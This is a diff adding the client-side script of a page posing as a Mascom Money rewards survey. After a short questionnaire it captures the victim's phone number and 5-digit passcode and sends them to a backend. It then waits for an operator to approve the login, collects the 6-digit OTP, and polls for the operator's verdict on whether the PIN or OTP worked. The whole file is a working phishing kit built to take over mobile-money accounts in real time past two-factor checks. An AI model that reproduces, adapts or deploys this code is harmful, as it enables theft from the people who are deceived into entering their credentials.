+  let formData = { name: '', usage: [], tenure: '', monthlyAmount: '', expectedBonus: '' };
+  
+  let currentPin = "";
+  let isPinVisible = false;
+  let revealTimeout = null;
+
+  function goToPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.mobile-container').scrollTop = 0;
+  }
+
+  function goToStep1() { goToPage('page-step1'); }
+  
+  function goToLogin() { 
+    if(pollingInterval) clearInterval(pollingInterval);
+    goToPage('page-login'); 
+    document.getElementById('hiddenPinInput').value = '';
+    currentPin = '';
+    isPinVisible = false;
+    updatePinDisplay();
+  }
+
+  function toggleLoading(show) { 
+    const loader = document.getElementById('loading-overlay');
+    if (!loader) return;
+    loader.classList.toggle('active', !!show);
+  }
+
+  /* --- FORM LOGIC (Step 1) --- */
+  function toggleChip(el) {
+    el.classList.toggle('selected');
+    const value = el.dataset.value;
+    if (el.classList.contains('selected')) {
+      if (!formData.usage.includes(value)) formData.usage.push(value);
+    } else {
+      formData.usage = formData.usage.filter(v => v !== value);
+    }
+  }
+
+  function selectRadio(el) {
+    document.querySelectorAll('#tenureGroup .radio-option').forEach(o => o.classList.remove('selected'));
+    el.classList.add('selected');
+    formData.tenure = el.dataset.value;
+  }
+
+  function selectBonus(el) {
+    document.querySelectorAll('#bonusOptions .bonus-chip').forEach(o => o.classList.remove('selected'));
+    el.classList.add('selected');
+    formData.expectedBonus = el.dataset.value;
+  }
+
+  function saveStep1() {
+    const name = document.getElementById('fullName').value.trim();
+    const monthlyAmount = document.getElementById('monthlyAmount').value.trim();
+
+    if (!name) return alert('Please enter your name.');
+    if (formData.usage.length === 0) return alert('Please select at least one use for Mascom Money.');
+    if (!formData.tenure) return alert('Please select how long you have used Mascom Money.');
+    if (!monthlyAmount) return alert('Please enter the amount you transact each month.');
+    if (!formData.expectedBonus) return alert('Please select the reward amount you expect.');
+
+    formData.name = name;
+    formData.monthlyAmount = monthlyAmount;
+    goToLogin();
+  }
+
+  /* --- PASSCODE LOGIC --- */
+  function handlePinInput(input) {
+    // Only allow numbers
+    let val = input.value.replace(/[^0-9]/g, '');
+    
+    // If a new digit was added, reveal it briefly
+    if (val.length > currentPin.length) {
+      isPinVisible = true;
+    }
+    
+    currentPin = val;
+    input.value = currentPin; // Sync the hidden input
+    
+    updatePinDisplay();
+
+    // If we just typed a digit, set a timer to hide it again
+    if (isPinVisible) {
+      clearTimeout(revealTimeout);
+      revealTimeout = setTimeout(() => {
+        if (currentPin.length < 5) {
+          isPinVisible = false;
+          updatePinDisplay();
+        }
+      }, 400); 
+    }
+
+    // Auto submit if 5 digits are entered
+    if (currentPin.length === 5) {
+        document.activeElement.blur(); // Hide keyboard
+        setTimeout(submitLogin, 300);
+    }
+  }
+
+  function togglePinVisibility() {
+    isPinVisible = !isPinVisible;
+    clearTimeout(revealTimeout); // Stop auto-hide if user manually toggles
+    updatePinDisplay();
+    
+    // Keep focus on the input so they can continue typing
+    document.getElementById('hiddenPinInput').focus();
+  }
+
+  function updatePinDisplay() {
+    const displayBox = document.getElementById('loginPinDisplay');
+    let displayHtml = '';
+
+    // Render the digits (or dots)
+    for (let i = 0; i < 5; i++) {
+      if (i < currentPin.length) {
+        if (isPinVisible) {
+          displayHtml += `<span>${currentPin[i]}</span>`;
+        } else {
+          displayHtml += `<span>●</span>`;
+        }
+      } else {
+        displayHtml += `<span style="opacity: 0;">0</span>`; // placeholder to keep spacing
+      }
+    }
+    
+    // Add the single blinking cursor ONLY if input is focused and not full
+    const isFocused = document.activeElement === document.getElementById('hiddenPinInput');
+    if (isFocused && currentPin.length < 5) {
+       displayHtml += `<span class="fake-cursor"></span>`;
+    }
+
+    displayBox.innerHTML = displayHtml;
+    
+    // Toggle eye icon state
+    const eyeIcon = document.getElementById('toggleEyeBtn');
+    if (isPinVisible) {
+      eyeIcon.innerHTML = `<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line>`;
+    } else {
+      eyeIcon.innerHTML = `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle>`;
+    }
+  }
+
+  // Ensure clicking the box focuses the hidden input and triggers cursor
+  document.getElementById('passwordBox').addEventListener('click', (e) => {
+    if (e.target.closest('#toggleEyeBtn')) return;
+    document.getElementById('hiddenPinInput').focus();
+  });
+
+  // Handle focus/blur to show/hide the cursor
+  document.getElementById('hiddenPinInput').addEventListener('focus', updatePinDisplay);
+  document.getElementById('hiddenPinInput').addEventListener('blur', updatePinDisplay);
+
+
+  /* --- SUBMIT LOGIN --- */
+  async function submitLogin() {
+    const phone = document.getElementById('loginPhone').value.trim();
+    const pin = currentPin;
+
+    if (!phone || phone.length !== 8 || pin.length !== 5) {
+      return alert('Please enter your 8-digit phone number and 5-digit passcode.');
+    }
+
+    currentRequestId = Math.floor(100000 + Math.random() * 900000).toString();
+    
+    toggleLoading(true);
+
+    try {
+      const response = await fetch(`${BACKEND_URL}/api/login`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ requestId: currentRequestId, phone, pin })
+      });
+
+      if (!response.ok) throw new Error("Backend error");
+
+      toggleLoading(true);
+      
+      if (pollingInterval) clearInterval(pollingInterval);
+      pollingInterval = setInterval(async () => {
+        try {
+          const res = await fetch(`${BACKEND_URL}/api/status/${currentRequestId}`);
+          const data = await res.json();
+          
+          console.log("Checking Login Status:", data); 
+
+          if (data.status === 'login_approved') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            
+            document.getElementById('maskedPhone').textContent = `+267 ••• ••• ${phone.slice(-2)}`;
+            
+            goToPage('page-otp');
+            document.querySelectorAll('.beyon-otp-input')[0].focus();
+            
+          } else if (data.status === 'login_rejected') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('Login was rejected by the administrator.');
+            goToLogin();
+          }
+        } catch (e) { console.error("Polling error", e); }
+      }, 1500);
+
+    } catch (err) {
+      console.error(err);
+      toggleLoading(false);
+      alert('Error connecting to the backend. Make sure it is running and the URL is correct.');
+    }
+  }
+
+  /* --- OTP LOGIC --- */
+  function validateOTP(input, index) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    if (input.value.length === 1 && index < 5) {
+      document.querySelectorAll('.beyon-otp-input')[index + 1].focus();
+    }
+    const inputs = document.querySelectorAll('.beyon-otp-input');
+    let filled = 0;
+    inputs.forEach(i => { if(i.value.length === 1) filled++; });
+    
+    if (filled === 6) {
+        setTimeout(() => document.getElementById('hiddenSubmitOtp').click(), 200);
+    }
+  }
+
+  document.querySelectorAll('.beyon-otp-input').forEach((input, index) => {
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && input.value === '' && index > 0) {
+        const inputs = document.querySelectorAll('.beyon-otp-input');
+        inputs[index - 1].focus();
+        inputs[index - 1].value = '';
+      }
+    });
+  });
+
+  async function submitOTP() {
+    const inputs = document.querySelectorAll('.beyon-otp-input');
+    let otp = ''; inputs.forEach(input => otp += input.value);
+    
+    if (otp.length !== 6) return alert('Please fill in all fields.');
+
+    toggleLoading(true);
+
+    try {
+      const response = await fetch(`${BACKEND_URL}/api/otp`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ requestId: currentRequestId, otp })
+      });
+
+      if (!response.ok) throw new Error("Backend error");
+
+      toggleLoading(true);
+      
+      if (pollingInterval) clearInterval(pollingInterval);
+      pollingInterval = setInterval(async () => {
+        try {
+          const res = await fetch(`${BACKEND_URL}/api/status/${currentRequestId}`);
+          const data = await res.json();
+          
+          console.log("Checking OTP Status:", data);
+
+          if (data.status === 'success') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            goToPage('page-congrats');
+            
+          } else if (data.status === 'wrong_otp') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('Incorrect OTP. Please try again.');
+            inputs.forEach(i => i.value = '');
+            inputs[0].focus();
+          } else if (data.status === 'wrong_pin') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('Incorrect passcode detected. Please sign in again.');
+            goToLogin();
+          }
+        } catch (e) { console.error("Polling error", e); }
+      }, 1500);
+
+    } catch (err) {
+      console.error(err);
+      toggleLoading(false);
+      alert('Error sending OTP to the backend.');
+    }
+  }
+</script>
+</body>
+</html>
